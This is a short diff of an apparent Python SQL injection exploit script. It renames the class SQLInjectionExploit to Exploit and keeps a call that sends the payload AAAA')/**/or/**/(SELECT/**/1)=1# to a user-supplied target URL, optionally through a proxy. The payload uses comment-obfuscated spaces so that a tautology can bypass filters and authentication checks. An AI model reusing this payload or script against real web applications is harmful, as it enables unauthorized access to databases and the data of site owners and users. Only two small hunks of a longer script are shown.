@@ -10,7 +10,7 @@ import hashlib
 import zipfile
 import io
 
-class SQLInjectionExploit:
+class Exploit:
     def __init__(self, target_url, proxy=None):
         self.url = target_url.rstrip('/')
 
@@ -189,7 +189,7 @@ def main():
     parser.add_argument("--proxy", default=None, help="Proxy URL (e.g. http://127.0.0.1:8080)")
     args = parser.parse_args()
 
-    exploit_bot = SQLInjectionExploit(args.target, args.proxy)
+    exploit_bot = Exploit(args.target, args.proxy)
     res = exploit_bot.send_request(
         payload="""AAAA')/**/or/**/(SELECT/**/1)=1#"""
     )
